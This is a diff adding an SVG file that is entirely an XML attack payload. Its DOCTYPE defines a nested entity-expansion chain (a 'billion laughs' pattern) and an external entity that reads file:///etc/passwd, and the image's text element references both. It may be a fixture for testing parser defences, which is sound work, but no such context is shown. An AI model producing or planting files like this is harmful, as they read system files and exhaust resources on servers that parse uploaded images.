@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE svg [
+  <!ENTITY a "lollollollollollollollollollol">
+  <!ENTITY b "&a;&a;&a;&a;&a;&a;&a;&a;&a;&a;">
+  <!ENTITY c "&b;&b;&b;&b;&b;&b;&b;&b;&b;&b;">
+  <!ENTITY secret SYSTEM "file:///etc/passwd">
+]>
+<svg xmlns="http://www.w3.org/2000/svg" width="40" height="40"><text y="20">&c;&secret;</text></svg>
